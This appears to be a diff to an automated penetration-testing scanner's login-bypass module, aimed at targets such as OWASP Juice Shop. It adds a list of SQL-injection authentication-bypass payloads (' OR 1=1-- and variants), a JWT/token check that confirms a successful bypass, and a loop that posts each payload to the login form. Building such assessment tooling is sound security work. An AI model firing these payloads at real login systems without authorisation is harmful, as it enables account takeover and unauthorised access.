@@ -61,6 +61,22 @@ _TAUTOLOGY_PASSWORDS: tuple[str, ...] = (
     "0",
 )
 
+# SQL-injection authentication-bypass payloads for the USERNAME/email field. A
+# tautology that closes the string literal and comments out the rest makes the
+# login query return the first row, so the app issues a session WITHOUT valid
+# credentials. This is an auth bypass confirmed by a returned token/JWT — a
+# signal the error/boolean-based sqli_detect misses. Canonical on OWASP Juice
+# Shop: email = ' OR 1=1--.
+_SQLI_AUTH_PAYLOADS: tuple[str, ...] = (
+    "' OR 1=1--",
+    "' OR 1=1-- -",
+    "' OR '1'='1",
+    "') OR ('1'='1'--",
+    "admin'--",
+    "' OR 1=1#",
+    '" OR 1=1--',
+)
+
 # Body fragments strongly suggesting login failure.
 _FAILURE_MARKERS = (
     "invalid", "incorrect", "wrong", "try again", "login failed",
@@ -108,6 +124,20 @@ def _classify(resp, baseline_len: int, baseline_markers: set) -> tuple[bool, str
     """Classify a login response as success or failure."""
     body = (resp.text or "").lower()
     body_len = len(body)
+    raw = resp.text or ""
+
+    # JSON / REST auth success: a session token or JWT in the response. A failed
+    # login never returns one, so this is the strongest positive and is checked
+    # FIRST — before failure markers, since a 200 success body can still contain
+    # words like "unauthorized" elsewhere. A JWT header segment always starts
+    # with "eyJ" (base64 of {"alg). This is what lets SQLi/tautology auth bypass
+    # be confirmed on token-based APIs (e.g. Juice Shop {authentication:{token}}),
+    # which error/boolean-based sqli_detect cannot see.
+    if (re.search(r"eyJ[A-Za-z0-9_-]{6,}\.[A-Za-z0-9_-]{6,}\.[A-Za-z0-9_-]{6,}", raw)
+            or ('"authentication"' in body and '"token"' in body)
+            or (resp.status_code in (200, 201)
+                and '"token"' in body and '"error"' not in body)):
+        return True, "session token / JWT returned (auth success)"
 
     for m in _SUCCESS_MARKERS:
         if m in body and m not in baseline_markers:
@@ -165,14 +195,21 @@ def main():
     except Exception:
         pass
 
-    # Phase 1: GET login page, parse form
+    # Phase 1: GET login page, parse form.
+    # NON-FATAL: many REST/JSON login routes (e.g. Juice Shop's POST-only
+    # /rest/user/login) reset or 405 a GET — the Juice Shop 2026-12-20 run
+    # aborted the whole probe on a ConnectionReset here and never reached the
+    # SQLi-auth-bypass POSTs. When the GET fails we proceed with an empty
+    # baseline and rely on the caller-supplied username/password fields (the
+    # orchestrator passes them for JSON APIs).
+    html = ""
     try:
         r0 = sess.get(url, timeout=_REQ_TIMEOUT, allow_redirects=True)
+        html = r0.text or ""
     except Exception as e:
-        print(json.dumps({"error": f"GET {url}: {e}", "findings": []}))
-        return
+        trace.append({"phase": "get_login_page", "url": url,
+                      "error": str(e)[:160], "note": "non-fatal, continuing to POST probes"})
 
-    html = r0.text or ""
     baseline_len = len(html.lower())
 
     # Collect baseline markers present in the login form
@@ -198,6 +235,12 @@ def main():
         if not pass_field:
             pass_field = "password"
 
+    # If there was no HTML form to parse (e.g. a POST-only JSON login whose GET
+    # reset) and the caller supplied no field name, fall back to the near-
+    # universal REST login field so the SQLi-auth-bypass POSTs still run.
+    if not user_field:
+        user_field = "email"
+
     fm = _FORM_RE.search(html)
     if fm:
         raw_action = fm.group(1)
@@ -218,6 +261,45 @@ def main():
                             allow_redirects=False)
 
     # Phase 2: Test bypass payloads
+    # 2a0) SQL-injection authentication bypass (tautology in the username/email
+    # field). Highest-value and app-agnostic; tried first.
+    if user_field:
+        for inj in _SQLI_AUTH_PAYLOADS:
+            if time.time() > deadline:
+                break
+            data = dict(extras)
+            data[user_field] = inj
+            data[pass_field] = "x"
+            try:
+                s = requests.Session()
+                s.headers["User-Agent"] = _UA
+                s.verify = False
+                r = _post(s, form_action, data)
+                if r.status_code in (301, 302, 303) and r.headers.get("location"):
+                    loc = urljoin(form_action, r.headers["location"])
+                    if _in_scope(target, loc):
+                        r = s.get(loc, timeout=_REQ_TIMEOUT, allow_redirects=False)
+                success, note = _classify(r, baseline_len, baseline_markers)
+                trace.append({
+                    "technique": "sqli_auth_bypass", "payload": inj,
+                    "status": r.status_code, "len": len(r.text or ""),
+                    "success": success, "note": note,
+                })
+                if success:
+                    findings.append({
+                        "type": "auth_bypass",
+                        "subtype": "sqli_auth_bypass",
+                        "severity": "critical",
+                        "url": form_action,
+                        "evidence": (f"SQL injection in '{user_field}' "
+                                     f"({inj!r}) bypassed authentication. {note}"),
+                        "confirmed": True,
+                    })
+                    break
+            except Exception as e:
+                trace.append({"technique": "sqli_auth_bypass", "payload": inj,
+                              "error": str(e)[:200]})
+
     # 2a) PHP magic hash payloads
     for pwd in _MAGIC_HASH_MD5:
         if time.time() > deadline:
